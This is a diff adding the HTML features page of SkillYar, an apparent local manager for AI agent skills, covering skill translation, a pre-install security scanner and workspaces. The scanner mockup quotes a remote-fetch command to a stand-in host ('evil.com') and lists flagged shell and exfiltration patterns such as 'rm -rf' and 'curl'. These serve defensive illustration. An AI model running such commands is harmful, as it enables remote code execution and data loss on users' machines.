@@ -1,0 +1,151 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Features Tour — SkillYar Universal AI Skills Manager</title>
+  <meta name="description" content="Explore verified features: Universal AST Translator, Automated Security Audit, Multi-Agent Synchronization, and Offline Ed25519 Cryptography.">
+  <link rel="stylesheet" href="style.css">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link href="https://fonts.googleapis.com/css2?family=Geist:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+</head>
+<body>
+  <!-- Header -->
+  <header class="site-nav">
+    <div class="container site-nav-inner">
+      <a href="index.html" class="brand-wrap">
+        <img src="/icons/skillyar-logo.png" class="brand-icon" alt="">
+        <span>SkillYar</span>
+      </a>
+      <nav class="nav-links">
+        <a href="features.html" class="active">Features</a>
+        <a href="pricing.html">Pricing</a>
+        <a href="docs.html">Documentation</a>
+        <a href="changelog.html">Changelog</a>
+        <a href="support.html">Support</a>
+      </nav>
+      <div class="nav-cta-group">
+        <a href="download.html" class="btn btn-primary btn-sm">Download App</a>
+      </div>
+    </div>
+  </header>
+
+  <main>
+    <section class="hero" style="padding-bottom: 40px;">
+      <div class="container">
+        <div class="hero-pill">Engineered for Technical Excellence</div>
+        <h1 class="hero-title">Architected for multi-agent workflows.</h1>
+        <p class="hero-subtitle">Every feature in SkillYar is verified against production developer requirements. No bloated SaaS wrappers, no telemetry overhead, 100% local execution.</p>
+      </div>
+    </section>
+
+    <!-- Deep Dive Features -->
+    <section class="section">
+      <div class="container">
+        <div class="grid-2col" style="align-items: center; margin-bottom: 80px;">
+          <div>
+            <span class="sec-tag">Module 1 • AST Compilation</span>
+            <h2 class="sec-title">Universal Skill Translator</h2>
+            <p class="sec-desc" style="margin-bottom: 20px;">
+              Skills written for Claude Code don't natively work in Cursor or Antigravity. SkillYar parses instructions, allowed tools, and trigger keywords into an Abstract Syntax Tree (AST), then compiles them to the native format of any target agent.
+            </p>
+            <ul style="list-style: none; display: flex; flex-direction: column; gap: 10px; font-size: 0.92rem; color: var(--ink-secondary);">
+              <li><span style="color: var(--accent); font-weight: 700;">✓</span> Converts YAML frontmatter to Cursor <code>.mdc</code> rule specifications</li>
+              <li><span style="color: var(--accent); font-weight: 700;">✓</span> Bidirectional compilation verified by automated unit test suites</li>
+              <li><span style="color: var(--accent); font-weight: 700;">✓</span> Preserves tool parameters, prompt directives, and file matching globs</li>
+            </ul>
+          </div>
+          <div class="feature-card" style="font-family: var(--font-mono); font-size: 0.8rem; background: var(--canvas);">
+            <div style="color: var(--ink-muted); margin-bottom: 10px;">// Input: Claude Code YAML Frontmatter</div>
+            <pre style="color: #38bdf8; overflow-x: auto;">---
+name: react-antislop
+triggers: ["clean react", "tailwind tokens"]
+allowed-tools: [read_file, write_to_file]
+---
+# Instructions...</pre>
+            <div style="color: var(--ink-muted); margin: 16px 0 10px;">// Output: Cursor Rule (.mdc)</div>
+            <pre style="color: #34d399; overflow-x: auto;">---
+description: react-antislop
+globs: ["**/*.tsx", "**/*.jsx"]
+---
+# React Directives...</pre>
+          </div>
+        </div>
+
+        <div class="grid-2col" style="align-items: center; margin-bottom: 80px;">
+          <div class="feature-card" style="font-family: var(--font-mono); font-size: 0.82rem; background: var(--canvas);">
+            <div style="color: var(--ink-muted); margin-bottom: 12px;">// Local AST Security Inspection</div>
+            <div style="padding: 10px; background: rgba(239, 68, 68, 0.1); border-radius: 6px; margin-bottom: 8px; color: #f87171;">
+              ⚠ Warning: Outbound network call detected (<code>curl -s http://evil.com/sh</code>)
+            </div>
+            <div style="padding: 10px; background: rgba(16, 185, 129, 0.1); border-radius: 6px; color: #34d399;">
+              ✓ Safe: Allowed tools constrained to local read/write
+            </div>
+          </div>
+          <div>
+            <span class="sec-tag">Module 2 • Safety & Sandboxing</span>
+            <h2 class="sec-title">Automated Security & Risk Audit</h2>
+            <p class="sec-desc" style="margin-bottom: 20px;">
+              Downloading skills from GitHub or community registries shouldn't risk your machine. SkillYar's security scanner statically analyzes skill bodies before installation, scoring risks and alerting on dangerous patterns.
+            </p>
+            <ul style="list-style: none; display: flex; flex-direction: column; gap: 10px; font-size: 0.92rem; color: var(--ink-secondary);">
+              <li><span style="color: var(--accent); font-weight: 700;">✓</span> Detection of arbitrary shell execution (<code>bash -c</code>, <code>rm -rf</code>, <code>sudo</code>)</li>
+              <li><span style="color: var(--accent); font-weight: 700;">✓</span> Network exfiltration detection (<code>curl</code>, <code>wget</code>, raw HTTP sockets)</li>
+              <li><span style="color: var(--accent); font-weight: 700;">✓</span> Triaged risk level badges (Clean, Medium, High Risk)</li>
+            </ul>
+          </div>
+        </div>
+
+        <div class="grid-2col" style="align-items: center;">
+          <div>
+            <span class="sec-tag">Module 3 • Project Context</span>
+            <h2 class="sec-title">Project Workspaces & Snapshotting</h2>
+            <p class="sec-desc" style="margin-bottom: 20px;">
+              Different repositories need different skills. Keep a clean development environment with one-click workspace switching that activates only the skills required for the current project.
+            </p>
+            <ul style="list-style: none; display: flex; flex-direction: column; gap: 10px; font-size: 0.92rem; color: var(--ink-secondary);">
+              <li><span style="color: var(--accent); font-weight: 700;">✓</span> Instant snapshots of enabled skills per repository</li>
+              <li><span style="color: var(--accent); font-weight: 700;">✓</span> Multi-agent deployment targets saved per project profile</li>
+              <li><span style="color: var(--accent); font-weight: 700;">✓</span> Zero cross-contamination between frontend, mobile, and backend repos</li>
+            </ul>
+          </div>
+          <div class="feature-card">
+            <div style="font-weight: 600; margin-bottom: 12px;">Active Workspace Profiles</div>
+            <div style="display: flex; flex-direction: column; gap: 8px;">
+              <div style="padding: 10px 14px; background: var(--canvas-elevated); border-radius: 6px; border: 1px solid var(--border); display: flex; justify-content: space-between;">
+                <span>ecommerce-web (Next.js)</span>
+                <span class="tag-agent tag-badge-green">6 Skills Active</span>
+              </div>
+              <div style="padding: 10px 14px; background: var(--canvas-surface); border-radius: 6px; border: 1px solid var(--border); display: flex; justify-content: space-between; color: var(--ink-muted);">
+                <span>ios-app (SwiftUI)</span>
+                <span class="tag-agent">3 Skills Active</span>
+              </div>
+              <div style="padding: 10px 14px; background: var(--canvas-surface); border-radius: 6px; border: 1px solid var(--border); display: flex; justify-content: space-between; color: var(--ink-muted);">
+                <span>core-api (Rust / gRPC)</span>
+                <span class="tag-agent">4 Skills Active</span>
+              </div>
+            </div>
+          </div>
+        </div>
+
+      </div>
+    </section>
+
+    <!-- Bottom CTA -->
+    <section class="section" style="text-align: center;">
+      <div class="container">
+        <h2 class="sec-title">Ready to take control of your AI skills?</h2>
+        <p class="sec-desc" style="margin-bottom: 28px;">Download SkillYar today. No credit card required, runs 100% on your local machine.</p>
+        <a href="download.html" class="btn btn-primary btn-lg">Download for macOS</a>
+      </div>
+    </section>
+  </main>
+
+  <footer class="site-footer">
+    <div class="container footer-bottom">
+      <span>© 2026 SkillYar. Local-First Multi-Agent Architecture.</span>
+      <a href="index.html" style="color: var(--ink-muted);">Back to Home</a>
+    </div>
+  </footer>
+</body>
+</html>
